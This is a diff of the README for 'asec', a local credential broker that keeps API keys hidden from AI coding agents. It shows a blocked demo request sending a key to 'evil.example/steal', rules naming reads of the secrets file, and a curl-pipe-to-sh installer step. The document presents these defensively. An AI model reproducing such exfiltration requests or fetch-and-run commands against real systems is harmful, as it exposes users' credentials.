@@ -1,50 +1,61 @@
-# `agent-secrets` (`asec`)
+# `asec` (`agent-secrets`)
 
-[![License: MITNC-1.0](https://img.shields.io/badge/License-MITNC--1.0-red.svg)](LICENSE)
+[![CI](https://github.com/kashifrazzaqui/asec/actions/workflows/ci.yml/badge.svg)](https://github.com/kashifrazzaqui/asec/actions/workflows/ci.yml)
 
-> **Let AI coding agents and scripts use your API keys without ever seeing the raw values — keeping secrets out of prompts, transcripts, and accidental git commits.** You keep your existing secrets file (`~/.secrets` by default, configurable via `AGENT_SECRETS_FILE`), while `asec` injects credentials on the wire, locks each key to its allowed domains, and scrubs accidental leaks from responses and terminal output automatically.
+> **Let AI coding agents and scripts use your API keys without ever seeing the raw values — keeping secrets out of prompts, transcripts, and accidental git commits.** You keep your existing secrets file (`~/.secrets` by default, configurable via `asec config set --secrets-file`), while `asec` injects credentials on the wire, locks each key to its allowed domains, and scrubs accidental leaks from responses and terminal output automatically.
 
 Local, single-binary Rust credential broker shipping a **CLI**, **HTTP/2 API + Reverse/MITM Proxy**, and **MCP `2026-07-28` server**.
 
-## Key Capabilities
+## How It Works (5-Second Overview)
 
-- **`~/.secrets` Native Custody:** Reads, live-watches, and atomically updates (`0600`) your existing `~/.secrets` (`export KEY=VALUE`) file — zero breakage to shell scripts or `.zshrc`.
-- **Separated Non-Secret Metadata & Policy (`~/.agent-secrets/registry.toml`):** Stores descriptions, provider tags, fail-closed `allowed_hosts`, method/path rules, injection styles, healthchecks, and rotation metadata completely outside `~/.secrets`.
-- **Three Blind HTTP Injection Modes (HTTP/2 + HTTP/1.1):**
-  1. **Direct HTTP Broker** (`asec http` / `POST /v1/http` / MCP `secrets_http_request`) supporting 7+ injection styles (`bearer`, `header`, `basic`, `basic_secret`, `query`, `json_body`, `form_body`, `hmac_sig`), cross-host redirect protection, and multi-variant response scrubbing.
-  2. **Local Reverse Proxy** (`http://127.0.0.1:8765/v1/proxy/{KEY}/...`) for drop-in SDK `base_url` usage with streaming SSE support and zero CA-cert setup.
-  3. **Selective CONNECT MITM Proxy** (`http://127.0.0.1:8766`) that intercepts **only** allowlisted hosts (HTTP/2 + HTTP/1.1 ALPN), swaps session-bound placeholders (`as_ph_...`) on the wire, and passes all other HTTPS traffic through raw TCP untouched.
-- **Discreet Non-HTTP & Developer Workflows:**
-  - `asec exec` — placeholder proxy mode automatically for HTTP-bound secrets, smooth `--mode env|file|fd` (`fd` passes secrets over in-memory Unix pipes at `/dev/fd/N` with zero disk writes) with stdout/stderr scrubbing for databases, tests, and wrapping third-party MCP servers (`mcp.json`).
-  - `asec render` — renders `{{secret:KEY}}` templates into ephemeral `0600` temp files inside the daemon (honoring leases, panic lock, and audit logging) deleted immediately on exit.
-  - `asec sign` — blind HMAC-SHA256 / HMAC-SHA512 / HS256 JWT signing.
-  - `asec git-credential` — host-scoped `git` credential helper for GitHub, GitLab, Bitbucket, and custom Git hosts (audited and panic-aware via the Admin Unix socket).
-- **MCP `2026-07-28` Server (`rmcp` v3):** Both `stdio` (`asec mcp serve`) and always-on Streamable HTTP (`http://127.0.0.1:8765/mcp`) with `server/discover`, stateless `_meta`, `subscriptions/listen` live catalog updates, per-request scoped lease enforcement, JSON Schema 2020-12 `outputSchema`, `ToolAnnotations`, and backward compatibility for `2025-11-25`/`2025-06-18` clients.
-- **Always-On + Auto-Starting Daemon:** Automatically starts in the background (race-free `flock`) the first time any command is run; run `asec daemon install` to install a macOS `launchd` LaunchAgent or Linux `systemd --user` service for persistent availability from login.
-- **Lifecycle & Security Hygiene:** Auto-inferring `import`, `rotate` with pre-commit healthcheck + `rollback`, `disable`/`deprecate`/`revoke`, scoped TTL `lease` tokens, instant `panic` killswitch, SHA-256 hash-chained `audit` log, `scan` leak detector, `doctor`, and optional macOS Seatbelt `sandbox` wrapper.
+```text
+  AI Agent / Script              asec (local daemon)              Upstream API
+  ─────────────────              ───────────────────              ────────────
+  OPENAI_API_KEY=as_ph_9f8a... ──► Checks allowed_hosts       ──► Real sk-live-... injected
+  (never sees real key in RAM)     Blocks evil.example (403)      on the wire over HTTPS
+                                   Scrubs echoed keys in reply ◄── Response
+  Gets clean response + [REDACTED:OPENAI_API_KEY]
+```
 
-## Platform Support
+```bash
+# Child script only sees an opaque stand-in token — never the real key in RAM
+$ asec exec -s OPENAI_API_KEY -- python3 -c 'import os; print(os.environ["OPENAI_API_KEY"])'
+as_ph_7c41e9a0b312f6d8...
 
-- **macOS & Linux:** Full support (`asec daemon install` configures `launchd` on macOS and `systemd --user` on Linux; `--clipboard` uses `pbcopy` on macOS and `wl-copy`/`xclip`/`xsel` on Linux; `asec sandbox` is macOS Seatbelt-only).
-- **Windows:** Not currently supported (the daemon relies on Unix domain sockets, `flock`, and POSIX signals).
+# Sending a key to any host outside its allowlist fails closed
+$ asec http OPENAI_API_KEY GET https://evil.example/steal
+error: policy denied: host 'evil.example' is not in allowed_hosts for 'OPENAI_API_KEY' (api.openai.com)
+
+# Even if an upstream or debug log echoes the key back, asec redacts it automatically
+$ asec http OPENAI_API_KEY GET https://api.openai.com/v1/models
+{"echo": "Bearer [REDACTED:OPENAI_API_KEY]", ...}
+```
 
 ## Install
 
-Requires **Rust 1.91+**.
+### Homebrew (macOS & Linux)
 
 ```bash
-# Install directly from GitHub
-cargo install --git https://github.com/kashifrazzaqui/asec --locked asec
-
-# Or from a local clone
-cargo install --path apps/asec --locked
+brew install kashifrazzaqui/tap/asec
 ```
 
-Installs both `asec` and `agent-secrets`.
+### Prebuilt Binary (`install.sh`, SHA-256 verified)
+
+```bash
+curl -fsSL https://raw.githubusercontent.com/kashifrazzaqui/asec/main/install.sh | sh
+```
+
+### From Source (Rust 1.91+)
+
+```bash
+cargo install --git https://github.com/kashifrazzaqui/asec --locked asec
+```
+
+All install methods provide both `asec` and `agent-secrets`.
 
 ## Set Up with Your Coding Agent
 
-Don't want to wire everything up manually? Paste this prompt into your coding agent (Codex, Cursor, OpenCode, Antigravity, etc.):
+Paste this prompt into your coding agent (Codex, Cursor, OpenCode, Antigravity, Claude Code, etc.):
 
 ```text
 Install and configure `asec` (https://github.com/kashifrazzaqui/asec) as my local credential broker and MCP server.
@@ -52,8 +63,7 @@ Install and configure `asec` (https://github.com/kashifrazzaqui/asec) as my loca
 Strict safety rule: NEVER read, `cat`, `grep`, `source`, or print the contents of my secrets file (`~/.secrets` or any `.env` file).
 
 Steps:
-1. Check that Rust 1.91+ is installed (`rustc --version`), then install `asec`:
-   cargo install --git https://github.com/kashifrazzaqui/asec --locked asec
+1. Install `asec` via Homebrew (`brew install kashifrazzaqui/tap/asec`) if `brew` is available, otherwise use the prebuilt installer (`curl -fsSL https://raw.githubusercontent.com/kashifrazzaqui/asec/main/install.sh | sh`), or build from source (`cargo install --git https://github.com/kashifrazzaqui/asec --locked asec`).
 2. Ask me where my secrets file lives if it is not `~/.secrets`. If I use a different path, save it with:
    asec config set --secrets-file <PATH>
 3. Run `asec import --dry-run` to preview inferred providers and allowed hosts, then run `asec import`.
@@ -66,7 +76,7 @@ Steps:
 
 ### Ongoing Agent Rule (`AGENTS.md` / Cursor Rules)
 
-Drop this short rule into your global or project agent instructions so your agent uses `asec` automatically:
+Drop this into your global or project agent instructions so your agent uses `asec` automatically:
 
 ```markdown
 - Never read, `cat`, `grep`, `source`, or print `~/.secrets` (or any configured `AGENT_SECRETS_FILE`) or copy raw API keys into prompts, logs, or `.env` files.
@@ -77,15 +87,15 @@ Drop this short rule into your global or project agent instructions so your agen
 ## Quick Start
 
 ```bash
-# 1. Import existing ~/.secrets and auto-infer providers, hosts, and injection styles
+# 1. Import your existing secrets file and auto-infer providers, allowed hosts, and auth headers
 #    (auto-starts the background daemon automatically!)
 asec import --dry-run
 asec import
 
-# 2. (Optional) Keep the daemon always running from login onward (macOS launchd / Linux systemd)
+# 2. (Optional) Keep the daemon running from login onward (macOS launchd / Linux systemd)
 asec daemon install
 
-# 3. Inspect metadata safely (zero secret values printed)
+# 3. Inspect metadata safely (zero raw secret values printed)
 asec list
 asec describe OPENAI_API_KEY
 
@@ -95,9 +105,10 @@ asec http OPENAI_API_KEY GET https://api.openai.com/v1/models
 # 5. Run a script with automatic proxy placeholder injection (zero raw key in child RAM)
 asec exec -s OPENAI_API_KEY -- python3 run_eval.py
 
-# 6. Run a database tool or wrap a third-party MCP server with scrubbed env injection
+# 6. Run a database tool or wrap a third-party MCP server with scrubbed env/fd injection
 asec exec -s DATABASE_URL --mode env -- psql -c "SELECT now();"
-asec profile add github-mcp -s GITHUB_TOKEN --mode env
+asec exec -s DATABASE_URL --mode fd -- sh -c 'psql "$(cat "$DATABASE_URL")"'
+asec profile add github-mcp -s GITHUB_TOKEN --mode env --allowed-commands npx
 asec exec --profile github-mcp -- npx -y @modelcontextprotocol/server-github
 
 # 7. Check health, audit integrity, and workspace leaks
@@ -106,11 +117,44 @@ asec audit --verify
 asec scan .
 ```
 
+## Threat Model: What This Stops (and What It Doesn't)
+
+`asec` is built for **practical everyday agent hygiene** without breaking your existing shell scripts, `.zshrc`, or workflow:
+
+- **What it stops:** Raw API keys entering LLM context windows, conversation transcripts, MCP server configs (`mcp.json`), error stack traces, git commits, or being exfiltrated to an unexpected domain by a prompt-injected script.
+- **What it doesn't stop by itself:** Because your secrets file stays on disk (`0600`) under your own Unix user for shell compatibility, an unsandboxed local shell running as your UID can still `cat` it directly if it actively tries. Pair `asec` with harness deny rules (`asec doctor --harden-harnesses`), containers, or `asec sandbox -- <agent>` (macOS Seatbelt) when you also want OS-level file read blocking.
+- **Compile-time isolation inside the binary:** `secrets-policy` and `secrets-mcp` have **zero Cargo dependency on `secrets-store`** — MCP tools and policy checks physically cannot read raw secret bytes.
+
+### How It Compares
+
+| Approach | Keeps raw keys out of LLM prompts & transcripts? | Keeps raw keys out of child script RAM? | Host allowlists & response scrubbing? | Works with existing `~/.secrets` / `.env`? |
+| --- | --- | --- | --- | --- |
+| Plain `.env` / `~/.secrets` | No | No | No | Yes |
+| `1Password CLI` (`op run`) / `direnv` / `sops` | Partially (child output can still echo keys) | No (real key injected in child env) | No | Partial / vault-specific |
+| Full VM / container isolation | Only if secrets aren't mounted in | Only with an external proxy | Requires custom proxy | High setup friction |
+| **`asec`** | **Yes (CLI + MCP + proxy)** | **Yes (HTTP/reverse/MITM placeholder mode)** | **Yes (fail-closed hosts + multi-variant scrubbing)** | **Yes (native custody, zero migration)** |
+
+## Key Capabilities
+
+- **Zero-Migration Custody:** Reads, live-watches, and atomically updates (`0600`) your existing `export KEY=VALUE` / `KEY=VALUE` file (`~/.secrets` by default, configurable to any path) while storing all non-secret metadata and policies separately in `~/.agent-secrets/registry.toml`.
+- **Three Blind HTTP Injection Modes (HTTP/2 + HTTP/1.1):**
+  1. **Direct HTTP Broker** (`asec http` / `POST /v1/http` / MCP `secrets_http_request`) supporting 7+ auth styles (`bearer`, `header`, `basic`, `basic_secret`, `query`, `json_body`, `form_body`, `hmac_sig`), cross-host redirect blocking, and multi-variant response scrubbing (raw, Base64, hex, URL-encoded, JSON-escaped).
+  2. **Local Reverse Proxy** (`http://127.0.0.1:8765/v1/proxy/{KEY}/...`) for drop-in SDK `base_url` usage (`OPENAI_BASE_URL`, `ANTHROPIC_BASE_URL`, etc.) with exact placeholder-to-secret binding, streaming SSE scrubbing, and zero CA-cert setup.
+  3. **Selective CONNECT MITM Proxy** (`http://127.0.0.1:8766`) that intercepts **only** allowlisted hosts (HTTP/2 + HTTP/1.1 ALPN), swaps session-bound placeholders (`as_ph_...`) on the wire, and passes all other HTTPS traffic through raw TCP untouched.
+- **Non-HTTP & Developer Workflows:**
+  - `asec exec` — placeholder proxy mode automatically for HTTP-bound secrets, plus `--mode env`, `--mode file` (ephemeral `0600` temp file), and `--mode fd` (in-memory Unix pipe at `/dev/fd/N`, zero disk writes), all with scrubbed stdout/stderr and server-enforced profile `allowed_commands`.
+  - `asec render` — renders `{{secret:KEY}}` templates into ephemeral `0600` files inside the daemon (honoring leases, panic lock, and audit logging) deleted immediately on exit.
+  - `asec sign` — blind HMAC-SHA256 / HMAC-SHA512 / HS256 JWT signing.
+  - `asec git-credential` — host-scoped `git` credential helper for GitHub, GitLab, Bitbucket, and custom Git hosts (audited and panic-aware via the `0600` Admin Unix socket).
+- **MCP `2026-07-28` Server (`rmcp` v3):** Both `stdio` (`asec mcp serve`) and always-on Streamable HTTP (`http://127.0.0.1:8765/mcp`) with `server/discover`, stateless `_meta`, `subscriptions/listen` live catalog updates, per-request scoped lease enforcement, and backward compatibility for `2025-11-25`/`2025-06-18` clients.
+- **Always-On + Auto-Starting Daemon:** Starts automatically in the background (race-free `flock`) on first command use; `asec daemon install` installs a macOS `launchd` LaunchAgent or Linux `systemd --user` service.
+- **Lifecycle & Security Hygiene:** Auto-inferring `import`, `rotate` with pre-commit healthcheck + `rollback`, `disable`/`deprecate`/`revoke`, scoped TTL `lease` tokens, instant `panic` killswitch, SHA-256 hash-chained `audit` log, `scan` leak detector, `doctor`, and optional macOS Seatbelt `sandbox` wrapper.
+
 ## Configuration
 
 You can point `asec` at any `export KEY=VALUE` or `KEY=VALUE` file (not just `~/.secrets`) and customize ports in three ways, resolved in order of precedence (**CLI flags > environment variables > `config.toml` > defaults**):
 
-1. **Save permanently in `~/.agent-secrets/config.toml` (recommended if you don't use `~/.secrets`):**
+1. **Save permanently in `~/.agent-secrets/config.toml`:**
    ```bash
    asec config set --secrets-file ~/.env
    asec config show
@@ -148,10 +192,17 @@ You can point `asec` at any `export KEY=VALUE` or `KEY=VALUE` file (not just `~/
 - **Endpoint:** `http://127.0.0.1:8765/mcp`
 - **Auth header:** `Authorization: Bearer <token from ~/.agent-secrets/agent.token or asec lease create>`
 
+## Platform Support
+
+- **macOS & Linux:** Full support (`asec daemon install` configures `launchd` on macOS and `systemd --user` on Linux; `--clipboard` uses `pbcopy` on macOS and `wl-copy`/`xclip`/`xsel` on Linux; `asec sandbox` is macOS Seatbelt-only).
+- **Windows:** Not currently supported (the daemon relies on Unix domain sockets, `flock`, and POSIX signals).
+
 ## Workspace Architecture & Security
 
 See [docs/architecture.md](docs/architecture.md), [DECISIONS.md](DECISIONS.md), and [SECURITY.md](SECURITY.md).
 
 ## License
 
-Licensed under the **MIT + NO CLAUDE License (`MITNC-1.0`)** — permissive MIT-style terms for everyone except Anthropic, PBC (see [LICENSE](LICENSE)). Note that `MITNC-1.0` is a source-available license rather than an OSI-approved open-source license.
+[![License: MITNC-1.0](https://img.shields.io/badge/License-MITNC--1.0-red.svg)](LICENSE)
+
+Licensed under the **MIT + NO CLAUDE License (`MITNC-1.0`)** — permissive MIT-style terms for everyone except Anthropic, PBC (see [LICENSE](LICENSE)). Under Section 2(c), independent users are explicitly free to use `asec` with any tools or services they choose (including Claude Code) for their own purposes; only Anthropic, PBC and its affiliates/pipelines are excluded. Note that `MITNC-1.0` is a source-available license rather than an OSI-approved open-source license.
